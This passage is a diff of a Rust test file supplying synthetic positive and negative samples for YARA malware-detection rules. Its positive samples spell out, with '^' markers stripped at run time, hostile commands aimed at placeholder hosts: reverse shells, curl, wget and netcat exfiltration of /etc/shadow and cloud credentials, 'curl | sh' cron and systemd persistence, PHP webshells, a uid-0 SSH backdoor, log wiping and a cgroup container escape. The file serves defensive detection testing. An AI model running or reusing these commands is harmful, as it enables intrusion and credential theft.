@@ -1,10 +1,11 @@
-//! Positive and negative samples for the built-in YARA rules repaired so that
-//! `signatures-db/yara` compiles with YARA-X.
+//! Positive and negative samples for the built-in YARA rules under
+//! `signatures-db/yara`.
 //!
-//! Every sample is synthetic: it is assembled at run time from the rule's own
-//! strings. In this file each indicator is written with a `^` inside it, which
-//! `part` strips, so this source file itself matches no rule (checked by
-//! `this_source_file_matches_no_rule`).
+//! Every sample is synthetic: it is assembled at run time from short lines
+//! that reproduce the shape of a real sample or of a benign file a rule used
+//! to fire on. In this file each indicator is written with a `^` inside it,
+//! which `part` strips, so this source file itself matches no rule (checked
+//! by `this_source_file_matches_no_rule`).
 
 #![allow(clippy::expect_used, clippy::panic)]
 
@@ -19,6 +20,8 @@ enum Header {
     Elf,
     Pe,
     MachO,
+    /// Universal (fat) Mach-O: the bytes CA FE BA BE.
+    Fat,
 }
 
 /// A buffer built from `parts` that `rule` must match. With `singles`, each
@@ -31,13 +34,15 @@ struct Positive {
 }
 
 /// A buffer built from `parts` that `rule` must not match: the shapes of the
-/// system binaries the repaired rules used to fire on, and the near misses of
-/// tightened branches.
+/// benign files the rules used to fire on, and the near misses of tightened
+/// branches. The rule `ANY` means no built-in rule may match.
 struct Negative {
     rule: &'static str,
     header: Header,
     parts: &'static [&'static str],
 }
+
+const ANY: &str = "*";
 
 const fn pos(rule: &'static str, header: Header, parts: &'static [&'static str]) -> Positive {
     Positive {
@@ -61,21 +66,48 @@ const fn neg(rule: &'static str, header: Header, parts: &'static [&'static str])
     Negative { rule, header, parts }
 }
 
-/// A run of base64 alphabet longer than the 200 characters
-/// `XPlat_Base64_Payload` looks for; expanded from this marker by `part`.
+/// Expanded by `part` into a run of 320 base64 characters, longer than the
+/// 200 that `XPlat_Base64_Payload` needs behind a decode call.
 const LONG_B64: &str = "<long-b64>";
 
 const POSITIVES: &[Positive] = &[
     // backdoor.yar
     pos(
         "Backdoor_Reverse_Shell",
-        Header::Text,
+        Header::Pe,
         &["WSASo^cketA", "cmd.e^xe", "CreatePro^cessA"],
     ),
     pos(
+        "Backdoor_Reverse_Shell",
+        Header::Pe,
+        &[
+            "WSASta^rtup",
+            "CreatePi^pe",
+            "PeekNamed^Pipe",
+            "CreatePro^cessW",
+            "cmd.e^xe",
+        ],
+    ),
+    pos(
+        "Backdoor_Persistence_Registry",
+        Header::Pe,
+        &[
+            r"SOFTWARE\Microsoft\Windows\CurrentVersion\R^un",
+            "RegSetValu^eExW",
+            "GetModuleFile^NameW",
+            "CopyFi^leW",
+        ],
+    ),
+    pos(
         "Backdoor_C2_Communication",
-        Header::Text,
-        &["InternetO^penA", "HttpSendRe^questA", "Sle^ep", "bea^con"],
+        Header::Pe,
+        &[
+            "InternetO^penA",
+            "HttpSendRe^questA",
+            "Sle^ep",
+            "cmd.exe ^/c",
+            "bea^con",
+        ],
     ),
     // cross_platform.yar
     pos(
@@ -92,46 +124,130 @@ const POSITIVES: &[Positive] = &[
         &["Runtime.getRun^time().exec(", "request.getPara^meter"],
     ),
     pos_single("XPlat_Webshell_Generic", Header::Text, &["@ev^al("]),
-    pos(
+    pos_single(
+        "XPlat_Webshell_Generic",
+        Header::Text,
+        &["<?php @sys^tem($_GET['c']); ?>"],
+    ),
+    pos_single(
         "XPlat_Base64_Payload",
         Header::Text,
-        &[LONG_B64, "base64_de^code", "ev^al("],
+        &["var s = 1; ev^al(atob(\"<long-b64>\"));"],
     ),
-    pos("XPlat_Base64_Payload", Header::Text, &["base64 ^-d", "| ba^sh"]),
+    pos_single(
+        "XPlat_Base64_Payload",
+        Header::Text,
+        &["exec(__import__('zlib').decompress(__import__('base64').b64de^code(b'<long-b64>')))"],
+    ),
+    pos_single(
+        "XPlat_Base64_Payload",
+        Header::Text,
+        &["<?php ev^al(gzinflate(base64_decode('<long-b64>'))); ?>"],
+    ),
+    pos_single(
+        "XPlat_Base64_Payload",
+        Header::Text,
+        &["IEX ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64^String('<long-b64>')))"],
+    ),
+    pos_single(
+        "XPlat_Base64_Payload",
+        Header::Text,
+        &["echo ZWNobyBoaQo= | base64 -^d | bash"],
+    ),
+    pos_single(
+        "XPlat_Base64_Payload",
+        Header::Text,
+        &["curl -s http://198.51.100.7/p | base64 --de^code | python3"],
+    ),
     pos(
         "XPlat_Credential_Harvester",
         Header::Text,
-        &["/etc/sha^dow", "/etc/pas^swd", ".s^sh/id_rsa"],
+        &[
+            "cp /etc/sha^dow /etc/pas^swd /tmp/.c/",
+            "cp ~/.s^sh/id_rsa /tmp/.c/",
+            "tar czf /tmp/.c.tgz /tmp/.c",
+        ],
+    ),
+    pos(
+        "XPlat_Credential_Harvester",
+        Header::MachO,
+        &[
+            "/Default/Login^ Data",
+            "login.key^chain-db",
+            ".s^sh/id_rsa",
+            ".aws/cred^entials",
+        ],
     ),
     pos(
         "XPlat_Credential_Harvester",
         Header::Text,
-        &[".s^sh/id_rsa", ".s^sh/id_ed25519", ".s^sh/known_hosts", ".kube/con^fig"],
+        &[
+            "Firefox/Pro^files",
+            "logins.^json",
+            "security find-generic-pass^word",
+            ".kube/con^fig",
+        ],
     ),
-    pos(
-        "XPlat_Credential_Harvester",
-        Header::Text,
-        &["Firefox/Pro^files", "logins.^json"],
-    ),
-    pos(
+    pos_single(
         "XPlat_Data_Exfiltration",
         Header::Text,
-        &["nsloo^kup", "base^64", "/etc/sha^dow"],
+        &["curl -s -F \"f=@/etc/sha^dow\" http://203.0.113.9/u"],
+    ),
+    pos_single(
+        "XPlat_Data_Exfiltration",
+        Header::Text,
+        &["wget --post-file=/root/.aws/cred^entials http://203.0.113.9/"],
+    ),
+    pos_single(
+        "XPlat_Data_Exfiltration",
+        Header::Text,
+        &["tar czf - /home | n^c 203.0.113.9 4444"],
+    ),
+    pos_single(
+        "XPlat_Data_Exfiltration",
+        Header::Text,
+        &["tar czf - /etc > /dev/t^cp/203.0.113.9/443"],
+    ),
+    pos_single(
+        "XPlat_Data_Exfiltration",
+        Header::Text,
+        &["nslookup $(cat /etc/hostname | base^64).x.example"],
+    ),
+    pos(
+        "XPlat_Container_Escape",
+        Header::Text,
+        &["ls -la /var/run/docker.^sock", "chroot /ho^st /bin/sh"],
     ),
     pos(
         "XPlat_Container_Escape",
         Header::Text,
         &[
-            "serviceaccount/to^ken",
-            "kubernetes.io/service^account",
-            "169.254.^169.254",
-            "nsenter ^-t 1",
+            "nsenter --tar^get 1 --mount --uts --ipc --net --pid -- bash",
+            "capsh --print | grep cap_sys_^admin",
         ],
     ),
     pos(
         "XPlat_Container_Escape",
         Header::Text,
-        &["/var/run/docker.^sock", "--privi^leged"],
+        &[
+            "mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp",
+            "echo 1 > /tmp/cgrp/x/notify_on_rel^ease",
+            "echo \"$host_path/cmd\" > /tmp/cgrp/release_ag^ent",
+        ],
+    ),
+    pos(
+        "XPlat_Container_Escape",
+        Header::Text,
+        &["ls /proc/1/ro^ot/etc", "nsenter --mo^unt=/proc/1/ns/mnt sh"],
+    ),
+    pos(
+        "XPlat_Container_Escape",
+        Header::Text,
+        &[
+            "cat /var/run/secrets/kubernetes.io/serviceacc^ount/token",
+            "curl http://169.254.^169.254/latest/meta-data/",
+            "chroot /ho^st",
+        ],
     ),
     // linux_malware.yar
     pos(
@@ -148,24 +264,142 @@ const POSITIVES: &[Positive] = &[
     pos(
         "Linux_Rootkit_Generic",
         Header::Elf,
-        &["LD_PRE^LOAD", "getden^ts64", "readd^ir"],
+        &["/etc/ld.so.pre^load", "dl^sym", "readd^ir", "/proc/net/t^cp"],
     ),
-    pos_single("Linux_Webshell_PHP", Header::Text, &["$default_action = 'Files^Man';"]),
-    pos_single("Linux_Webshell_PHP", Header::Text, &["<title>W^SO 2.5</title>"]),
+    pos(
+        "Linux_Rootkit_Generic",
+        Header::Elf,
+        &["sys_call_ta^ble", "getden^ts64"],
+    ),
+    pos(
+        "Linux_CryptoMiner_XMRig",
+        Header::Elf,
+        &["stratum+t^cp://pool.example:3333", "rx^/0"],
+    ),
+    pos_single(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &["bash -i >& /dev/t^cp/203.0.113.9/4444 0>&1"],
+    ),
+    pos(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &[
+            "f=TCPSock^et.open(\"203.0.113.9\",4444).to_i",
+            "exec sprintf(\"/bin/sh -i <&%d >&^%d 2>&%d\",f,f,f)",
+        ],
+    ),
+    pos_single(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &["c=TCPSock^et.new(\"203.0.113.9\",4444);while(cmd=c.gets);IO.po^pen(cmd,\"r\"){|io|c.print io.read}end"],
+    ),
+    pos(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &[
+            "s=socket.socket();s.connect((\"203.0.113.9\",4444))",
+            "os.dup2(s.file^no(),0); os.dup2(s.file^no(),1); os.dup2(s.file^no(),2)",
+            "pty.sp^awn(\"/bin/sh\")",
+        ],
+    ),
+    pos(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &[
+            "perl -e 'use Soc^ket;$i=\"203.0.113.9\";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));'",
+            "if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STD^IN,\">&S\");exec(\"/bin/sh -i\");};",
+        ],
+    ),
+    pos_single(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &["socat tcp-con^nect:203.0.113.9:4444 exec:\"bash -li\",pty,stderr,setsid"],
+    ),
+    pos(
+        "Linux_Webshell_PHP",
+        Header::Text,
+        &["<?p^hp", "$default_action = 'Files^Man';"],
+    ),
+    pos(
+        "Linux_Webshell_PHP",
+        Header::Text,
+        &["<?p^hp", "define('WSO_VER^SION', '2.5');"],
+    ),
+    pos_single(
+        "Linux_Webshell_PHP",
+        Header::Text,
+        &["<?php if(isset($_REQUEST['c'])){echo shell_exec($_PO^ST['c']);} ?>"],
+    ),
+    pos_single(
+        "Linux_Webshell_PHP",
+        Header::Text,
+        &["$p = proc_op^en($_GET['c'], $d, $pipes);"],
+    ),
+    pos_single(
+        "Linux_Webshell_PHP",
+        Header::Text,
+        &["preg_replace(\"/.*/e\", $_PO^ST['x'], \"\");"],
+    ),
     pos(
         "Linux_Log_Cleaner",
         Header::Text,
         &[
-            "/var/log/w^tmp",
-            "/var/log/last^log",
-            "/var/log/b^tmp",
-            "rm -rf /var/l^og/",
+            "unset HIST^FILE",
+            "echo > /var/log/w^tmp; echo > /var/log/b^tmp",
+            "shred -u /var/log/auth.l^og",
         ],
+    ),
+    pos_single(
+        "Linux_Log_Cleaner",
+        Header::Text,
+        &[r"sed -i '/203\.0\.113\.9/d' /var/log/auth.l^og"],
+    ),
+    pos("Linux_Log_Cleaner", Header::Elf, &["wtmpcl^ean", "/var/log/w^tmp"]),
+    pos_single(
+        "Linux_Persistence_Cron",
+        Header::Text,
+        &["(crontab -l 2>/dev/null; echo \"*/5 * * * * curl -fsSL http://203.0.113.9/s.sh | s^h\") | crontab -"],
+    ),
+    pos_single(
+        "Linux_Persistence_Cron",
+        Header::Text,
+        &["echo \"@reb^oot /tmp/.syst^emd\" >> /etc/crontab"],
+    ),
+    pos(
+        "Linux_Persistence_Cron",
+        Header::Text,
+        &["@reb^oot /tmp/.syst^emd", "cat /etc/cron^tab"],
     ),
     pos(
         "Linux_Persistence_SystemD",
         Header::Text,
-        &["/etc/systemd/sys^tem/", "ExecSt^art=", "/dev/s^hm/"],
+        &["/etc/systemd/sys^tem/sshd2.service", "ExecSt^art=/dev/shm/.x/kworker"],
+    ),
+    pos(
+        "Linux_Persistence_SystemD",
+        Header::Text,
+        &[
+            "[Serv^ice]",
+            "ExecSt^art=/bin/bash -c 'curl -fsSL http://203.0.113.9/i.sh | ba^sh'",
+        ],
+    ),
+    pos(
+        "Linux_SSH_Backdoor",
+        Header::Text,
+        &[
+            "chattr -ia /root/.ssh/authorized_k^eys",
+            "echo \"ssh-r^sa AAAAB3NzaC1yc2EAAAADAQABAAABAQC7 x@y\" >> /root/.ssh/authorized_k^eys",
+            "chattr +ia /root/.ssh/authorized_k^eys",
+        ],
+    ),
+    pos(
+        "Linux_SSH_Backdoor",
+        Header::Text,
+        &[
+            "user^add -o -u 0 -g 0 -M -d /root -s /bin/bash sysadm",
+            "sed -i 's/#PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_con^fig",
+        ],
     ),
     // linux_trojan.yar
     pos(
@@ -184,16 +418,41 @@ const POSITIVES: &[Positive] = &[
         &["/tmp/.X11-^unix/", "/bin/systemd-^daemon", "compress_^data"],
     ),
     pos(
+        "Linux_Trojan_RotaJakiro",
+        Header::Elf,
+        &["$HOME/.gv^fsd", "/.config/auto^start/", "wat^chdog"],
+    ),
+    pos(
         "Linux_Trojan_Doki",
         Header::Elf,
         &["docker.^sock", "nsen^ter", "dogechain.^info"],
     ),
     pos("Linux_Trojan_Kinsing", Header::Text, &["kdevtm^pfsi", "mass^can"]),
+    pos(
+        "Linux_Trojan_Kinsing",
+        Header::Text,
+        &["pkill -9 kthread^di", "cu^rl -s http://203.0.113.9/d.sh -o /tmp/d.sh"],
+    ),
+    pos(
+        "Linux_Trojan_Kinsing",
+        Header::Text,
+        &["echo /usr/local/lib/libsd^eamon.so > /etc/ld.so.pre^load", "kins^ing"],
+    ),
     // macos_malware.yar
+    pos("macOS_XCSSET", Header::Fat, &["pods_inf^ect", "com.apple.dt.Xc^ode"]),
     pos(
         "macOS_Shlayer_Adware",
         Header::Text,
         &["hdiutil a^ttach", "DMGIns^taller", "playerdown^load"],
+    ),
+    pos(
+        "macOS_Shlayer_Adware",
+        Header::Text,
+        &[
+            "curl -L -o \"$TMP^DIR/i\" http://203.0.113.9/i",
+            "chmod +^x \"$TMPDIR/i\"",
+            "xattr -d com.apple.quar^antine \"$TMPDIR/i\"",
+        ],
     ),
     pos(
         "macOS_Silver_Sparrow",
@@ -227,20 +486,50 @@ const POSITIVES: &[Positive] = &[
             "bas^e64",
         ],
     ),
+    pos_single(
+        "macOS_Keychain_Theft",
+        Header::Text,
+        &["security find-generic-pass^word -wa 'Chrome'"],
+    ),
+    pos_single(
+        "macOS_Keychain_Theft",
+        Header::Text,
+        &["security dump-key^chain -d login.key^chain"],
+    ),
     pos(
         "macOS_Keychain_Theft",
         Header::Text,
-        &["security dump-key^chain", "login.keychain^-db"],
+        &[
+            "dscl /Local/Default -auth^only \"$USER\" \"$PW\"",
+            "display dialog \"macOS needs your password\" default answer \"\" with hidden ans^wer",
+        ],
     ),
     pos(
         "macOS_Keychain_Theft",
         Header::Text,
         &["SecKeychain^Open", "SecItemCopy^Matching", "security ex^port"],
     ),
+    pos_single(
+        "macOS_AppleScript_Dropper",
+        Header::Text,
+        &["osascr^ipt -e 'do shell scr^ipt \"curl -s http://203.0.113.9/p | sh\"'"],
+    ),
     pos(
         "macOS_AppleScript_Dropper",
         Header::Text,
-        &["osascr^ipt -e", "do shell ^script", "with administrator ^privileges"],
+        &[
+            "osascr^ipt -e",
+            "do shell scr^ipt",
+            "cu^rl -fsSL http://203.0.113.9/p -o /tmp/p",
+        ],
+    ),
+    pos(
+        "macOS_AppleScript_Dropper",
+        Header::Text,
+        &[
+            "display dia^log \"Software Upd^ate requires your password\" default answer \"\" with hidden ans^wer",
+            "do shell scr^ipt \"echo \" & pw & \" | sudo -S true\"",
+        ],
     ),
     pos(
         "macOS_Dylib_Injection",
@@ -257,24 +546,45 @@ const POSITIVES: &[Positive] = &[
             "NSLink^Module",
         ],
     ),
-    pos(
+    pos_single(
         "macOS_Dylib_Injection",
         Header::Text,
-        &["DYLD_LIBRARY^_PATH", "DYLD_FRAMEWORK^_PATH", "dlo^pen"],
+        &["launchctl setenv DYLD_INSERT_LI^BRARIES /Users/Shared/.l/libx.dylib"],
+    ),
+    pos_single(
+        "macOS_Dylib_Injection",
+        Header::Text,
+        &["DYLD_INSERT_LI^BRARIES=/tmp/.x/libhook.dylib /Applications/Safari.app/Contents/MacOS/Safari"],
+    ),
+    pos(
+        "macOS_Ransomware",
+        Header::Text,
+        &["Your files have been encry^pted!", "CCCry^pt"],
+    ),
+    pos(
+        "macOS_Ransomware",
+        Header::Text,
+        &["To decrypt your fi^les", "send 0.1 BTC to the bitcoin wal^let below"],
+    ),
+    pos_single("macOS_Gatekeeper_Bypass", Header::Text, &["spctl --master-dis^able"]),
+    pos_single(
+        "macOS_Gatekeeper_Bypass",
+        Header::Text,
+        &["defaults write com.apple.Launch^Services LSQuarantineEnabled -bool false"],
     ),
     pos(
         "macOS_Gatekeeper_Bypass",
         Header::Text,
         &[
-            "com.apple.quar^antine",
-            "removex^attr",
-            "defaults write com.apple.Launch^Services",
+            "curl -s -o /tmp/u http://203.0.113.9/u",
+            "chmod +^x /tmp/u",
+            "xattr -d com.apple.quar^antine /tmp/u",
         ],
     ),
-    pos_single(
-        "macOS_Gatekeeper_Bypass",
-        Header::Text,
-        &["xattr -d com.apple.quar^antine"],
+    pos(
+        "macOS_Camera_Mic_Spy",
+        Header::MachO,
+        &["AVCaptureSes^sion", "setActivation^Policy", "NSURLSes^sion"],
     ),
     pos("macOS_MachO_Suspicious", Header::MachO, &["UP^X!", "ptr^ace"]),
     // ransomware.yar
@@ -284,34 +594,201 @@ const POSITIVES: &[Positive] = &[
         &["Your files have been ^encrypted", "CryptEn^crypt"],
     ),
     pos(
+        "Ransomware_Generic_Strings",
+        Header::Text,
+        &["All your files have been loc^ked", "http://xyz.on^ion/pay"],
+    ),
+    pos(
         "Ransomware_File_Encryption_Pattern",
         Header::Pe,
-        &["CryptEn^crypt", "FindFirst^FileW", "FindNext^FileW", "Write^File"],
+        &[
+            "CryptEn^crypt",
+            "CryptGen^Key",
+            "FindFirst^FileW",
+            "FindNext^FileW",
+            "Write^File",
+            "MoveFile^ExW",
+            "GetLogical^Drives",
+        ],
     ),
     // trojan.yar
     pos(
         "Trojan_Process_Injection",
-        Header::Text,
+        Header::Pe,
         &["VirtualProt^ectEx", "WriteProcess^Memory", "CreateRemote^Thread"],
+    ),
+    pos(
+        "Trojan_Process_Injection",
+        Header::Pe,
+        &[
+            "NtUnmapView^OfSection",
+            "WriteProcess^Memory",
+            "SetThread^Context",
+            "ResumeT^hread",
+        ],
+    ),
+    pos(
+        "Trojan_Keylogger_Indicators",
+        Header::Pe,
+        &["SetWindowsHo^okExA", "GetKeyboard^State", "[BACKSP^ACE]", "[ENT^ER]"],
+    ),
+    pos(
+        "Trojan_Downloader_Generic",
+        Header::Pe,
+        &["URLDownloadTo^FileW", "ShellExec^uteW", "%TE^MP%"],
     ),
     // worm.yar
     pos(
+        "Worm_Network_Propagation",
+        Header::Pe,
+        &["NetShare^Enum", "CopyFi^leW", r"\\host\ADM^IN$\x.exe"],
+    ),
+    pos(
+        "Worm_Network_Propagation",
+        Header::Pe,
+        &["WNetEnumRe^sourceW", "WNetAddConn^ection2W", "CopyFi^leExW"],
+    ),
+    pos(
         "Worm_USB_Propagation",
         Header::Text,
-        &["autorun^.inf", "DRIVE_REMO^VABLE", "CopyFi^leA"],
+        &["autor^un.inf", "[auto^run]", "DRIVE_REMO^VABLE", "CopyFi^leA"],
+    ),
+    pos(
+        "Worm_USB_Propagation",
+        Header::Text,
+        &[
+            "Set f = fso.CreateTextFile(d & \"autor^un.inf\")",
+            "f.WriteLine \"[auto^run]\"",
+            "If d.Drive^Type = 1 Then",
+            "fso.CopyFi^le WScript.ScriptFullName, d & \"x.vbs\"",
+        ],
     ),
     pos(
         "Worm_Email_Spreader",
         Header::Text,
         &["MAIL F^ROM:", "RCPT ^TO:", "GetAddress^Book"],
     ),
+    pos("Worm_Email_Spreader", Header::Text, &["MAPISend^Mail", "wab^32.dll"]),
+    // potentially_unwanted.yar
+    pos(
+        "PUA_Remote_Admin_Tool",
+        Header::Pe,
+        &["TeamVie^wer", "sil^ent", "CreateSer^vice"],
+    ),
+    pos(
+        "PUA_Adware_Generic",
+        Header::Text,
+        &["adverti^sing", "spons^ored", "BrowserHel^per"],
+    ),
+    // common_packers.yar
+    pos_single("PECompact_Packed", Header::Pe, &["PECom^pact2"]),
     // upx.yar
     pos("UPX_Packed", Header::Pe, &["UP^X1", "UP^X2"]),
 ];
 
+/// Windows API names as an import library (`.lib`/`.a` archive), a header
+/// or a binding crate lists them: not a program.
+const IMPORT_LIBRARY: &[&str] = &[
+    "!<arch>",
+    "WSASo^cketA",
+    "WSASta^rtup",
+    "CreatePro^cessA",
+    "CreatePi^pe",
+    "PeekNamed^Pipe",
+    "InternetO^penA",
+    "HttpOpenRe^questA",
+    "HttpSendRe^questA",
+    "Sle^ep",
+    "CryptEn^crypt",
+    "CryptGen^Key",
+    "RegSetValu^eExA",
+    "GetModuleFile^NameA",
+    "VirtualAll^ocEx",
+    "WriteProcess^Memory",
+    "CreateRemote^Thread",
+    "OpenPro^cess",
+    "NtUnmapView^OfSection",
+    "SetThread^Context",
+    "ResumeT^hread",
+    "SetWindowsHo^okExA",
+    "GetAsyncKey^State",
+    "GetKeyboard^State",
+    "URLDownloadTo^FileA",
+    "ShellExec^uteA",
+    "NetShare^Enum",
+    "NetUse^Add",
+    "WNetAddConn^ection2A",
+    "WNetEnumRe^sourceA",
+    "CopyFi^leA",
+    "GetDriveT^ypeA",
+    "GetLogical^Drives",
+    "FindFirst^FileW",
+    "FindNext^FileW",
+    "Write^File",
+    "MAPISend^Mail",
+    "CreateSer^vice",
+    "StartSer^vice",
+];
+
 const NEGATIVES: &[Negative] = &[
-    // XPlat_Base64_Payload: decode and exec names without a payload blob (vim),
-    // and a native executable that carries a blob (rustup).
+    // Windows rules on import libraries and binding sources.
+    neg(ANY, Header::Text, IMPORT_LIBRARY),
+    // Backdoor_Reverse_Shell: Rust std for Windows, CPython subprocess.py.
+    neg(
+        "Backdoor_Reverse_Shell",
+        Header::Pe,
+        &[
+            "WSASo^cketW",
+            "WSASta^rtup",
+            "CreatePro^cessW",
+            "cmd.e^xe",
+            "CreateNamedPi^peW",
+        ],
+    ),
+    neg(
+        "Backdoor_Reverse_Shell",
+        Header::Text,
+        &[
+            "comspec = os.environ.get(\"COMSPEC\", \"cmd.e^xe\")",
+            "hp, ht, pid, tid = _winapi.CreatePro^cess(executable, args,",
+            "unix_shell = ('/system/bin/sh' if hasattr(sys, 'getandroidapilevel') else '/bin/sh')",
+            "import soc^ket",
+        ],
+    ),
+    // Backdoor_Persistence_Registry: an application that starts at login.
+    neg(
+        "Backdoor_Persistence_Registry",
+        Header::Pe,
+        &[
+            r"SOFTWARE\Microsoft\Windows\CurrentVersion\R^un",
+            "RegSetValu^eExW",
+            "RegCreateKe^yExW",
+        ],
+    ),
+    // Backdoor_C2_Communication: an updater.
+    neg(
+        "Backdoor_C2_Communication",
+        Header::Pe,
+        &[
+            "InternetO^penA",
+            "InternetRead^File",
+            "HttpSendRe^questA",
+            "Sle^ep",
+            "heart^beat",
+            "base^64",
+        ],
+    ),
+    // XPlat_Webshell_Generic: Perl's POSIX.pm uses $_ as a variable.
+    neg(
+        "XPlat_Webshell_Generic",
+        Header::Text,
+        &[
+            "sub system { usage \"system(command)\" if @_ != 1; CORE::sys^tem($_[0]); }",
+            "    exec($_);",
+        ],
+    ),
+    // XPlat_Base64_Payload: decode and exec names without a payload blob
+    // (vim), native executables that carry a blob (rustup).
     neg(
         "XPlat_Base64_Payload",
         Header::Text,
@@ -322,12 +799,48 @@ const NEGATIVES: &[Negative] = &[
         Header::Elf,
         &[LONG_B64, "base64_de^code", "ex^ec("],
     ),
+    // Minified JavaScript: a base64 data URI, atob on a variable, Function
+    // and eval elsewhere (markdown-it.min.js).
     neg(
         "XPlat_Base64_Payload",
-        Header::MachO,
-        &[LONG_B64, "base64_de^code", "ev^al("],
+        Header::Text,
+        &[
+            "var font=\"data:font/woff2;base64,<long-b64>\";",
+            "function d(e){return at^ob(e)}",
+            "var g=new Func^tion(\"return this\")();",
+            "ev^al(code);",
+        ],
     ),
-    // XPlat_Credential_Harvester: passwd(1), ssh(1), NSS and XProtect.
+    // Bundled HTML: a decoded literal that is not executed (Go trace viewer).
+    neg(
+        "XPlat_Base64_Payload",
+        Header::Text,
+        &[
+            "<script>",
+            "const bytes = Uint8Array.from(at^ob(\"<long-b64>\"), c => c.charCodeAt(0));",
+            "window.ev^al(\"1\");",
+            "</script>",
+        ],
+    ),
+    // A test file with a decoded blob and exec elsewhere (test_gettext.py).
+    neg(
+        "XPlat_Base64_Payload",
+        Header::Text,
+        &[
+            "GNU_MO_DATA = base64.b64de^code(b'''",
+            LONG_B64,
+            "''')",
+            "exec(compile(src, fn, 'exec'))",
+        ],
+    ),
+    // A secret decoded into a file.
+    neg(
+        "XPlat_Base64_Payload",
+        Header::Text,
+        &["echo \"$CERT\" | base64 -^d > cert.pem", "bash deploy.sh"],
+    ),
+    // XPlat_Credential_Harvester: passwd(1), ssh(1), NSS, XProtect, a cloud
+    // CLI (uv), a container client (podman-remote), an editor filetype list.
     neg(
         "XPlat_Credential_Harvester",
         Header::Elf,
@@ -348,13 +861,52 @@ const NEGATIVES: &[Negative] = &[
         Header::MachO,
         &["logins.^json", "key4.^db", "cert9.^db"],
     ),
-    // XPlat_Data_Exfiltration: the DNS lookup tool.
+    neg(
+        "XPlat_Credential_Harvester",
+        Header::MachO,
+        &[".aws/cred^entials", ".aws/con^fig", ".s^sh/id_rsa", ".s^sh/id_ed25519"],
+    ),
+    neg(
+        "XPlat_Credential_Harvester",
+        Header::MachO,
+        &[".s^sh/id_rsa", ".docker/config.^json", ".kube/con^fig"],
+    ),
+    neg(
+        "XPlat_Credential_Harvester",
+        Header::Text,
+        &[
+            "au BufNewFile,BufRead */.aws/con^fig,*/.aws/cred^entials setf confini",
+            "au BufNewFile,BufRead */.kube/con^fig setf yaml",
+            "au BufNewFile,BufRead */.docker/config.^json setf json",
+            "au BufNewFile,BufRead *.env setf sh",
+            "au BufNewFile,BufRead */.gnu^pg/gpg.conf setf gpg",
+        ],
+    ),
+    // XPlat_Data_Exfiltration: the DNS lookup tool, curl's manual, a backup
+    // over ssh.
     neg(
         "XPlat_Data_Exfiltration",
         Header::MachO,
         &["nsloo^kup", "base^64", "credent^ials"],
     ),
-    // XPlat_Container_Escape: containerd and docker-buildx.
+    neg(
+        "XPlat_Data_Exfiltration",
+        Header::Text,
+        &[
+            " cu^rl -d \"name=curl\" https://example.com",
+            " cu^rl -d @filename https://example.com",
+            "comes to user credent^ials.",
+            "~/.s^sh/known_hosts",
+            " cu^rl -F \"file=@localfile\" https://example.com",
+        ],
+    ),
+    neg(
+        "XPlat_Data_Exfiltration",
+        Header::Text,
+        &["tar czf - /srv | s^sh backup@host \"cat > /b/srv.tgz\""],
+    ),
+    // XPlat_Container_Escape: containerd, docker-buildx, a docker-in-docker
+    // CI job, the nsenter manual.
     neg(
         "XPlat_Container_Escape",
         Header::Elf,
@@ -369,29 +921,217 @@ const NEGATIVES: &[Negative] = &[
             "169.254.^169.254",
         ],
     ),
+    neg(
+        "XPlat_Container_Escape",
+        Header::Text,
+        &[
+            "services:",
+            "  - docker:dind",
+            "variables:",
+            "  DOCKER_HOST: unix:///var/run/docker.^sock",
+            "script:",
+            "  - docker run --privi^leged -v /var/run/docker.^sock:/var/run/docker.sock docker:24 docker info",
+        ],
+    ),
+    neg(
+        "XPlat_Container_Escape",
+        Header::Text,
+        &[
+            "nsenter --tar^get $PID --mount --uts --ipc --net --pid",
+            "requires CAP_SYS_^ADMIN in the target user namespace",
+        ],
+    ),
+    // Linux_Tsunami_Backdoor: an IRC client.
+    neg(
+        "Linux_Tsunami_Backdoor",
+        Header::Elf,
+        &[
+            "PRIV^MSG", "JOIN ^#", "NICK^ ", "PING ^:", "PONG ^:", "U^DP", "S^YN", "UNKN^OWN", "pop^en", "exec^vp",
+        ],
+    ),
     // Linux_Privilege_Escalation: runc, ctr, bwrap, fuse-overlayfs.
     neg(
         "Linux_Privilege_Escalation",
         Header::Elf,
         &["/proc/sys/ker^nel/", "/proc/kall^syms", "overl^ayfs", "memfd_^create"],
     ),
-    // Linux_Rootkit_Generic: gpgconf.
+    // Linux_Rootkit_Generic: gpgconf, libasan, man-db's libman.
     neg(
         "Linux_Rootkit_Generic",
         Header::Elf,
         &["/proc/self/^exe", "LD_PRE^LOAD", "__libc_start^_main", "readd^ir"],
     ),
-    // Linux_Webshell_PHP: Chromium locale pack, bluetoothd.
+    neg(
+        "Linux_Rootkit_Generic",
+        Header::Elf,
+        &[
+            "/proc/self/m^aps",
+            "/proc/self/^exe",
+            "LD_PRE^LOAD",
+            "getden^ts64",
+            "getden^ts",
+            "readd^ir",
+            "dl^sym",
+            "init_mod^ule",
+        ],
+    ),
+    neg(
+        "Linux_Rootkit_Generic",
+        Header::Elf,
+        &["LD_PRE^LOAD", "/etc/ld.so.pre^load", "getden^ts64", "readd^ir"],
+    ),
+    // Linux_Reverse_Shell: Ruby's net/http and drb, the bash manual, the pty
+    // module's documentation, the socat manual, a Perl one-liner.
+    neg(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &[
+            "require 'soc^ket'",
+            "@socket = TCPSock^et.open(conn_addr, conn_port, @local_host, @local_port)",
+            "line = @socket.gets",
+            "IO.po^pen(cmd)",
+        ],
+    ),
+    neg(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &[
+            "/dev/t^cp/host/port",
+            "If host is a valid hostname or Internet address, and port is an integer port number",
+            "mkfifo /tmp/^fifo",
+        ],
+    ),
+    neg(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &["import p^ty", "pty.sp^awn(\"/bin/sh\")"],
+    ),
+    neg(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &[
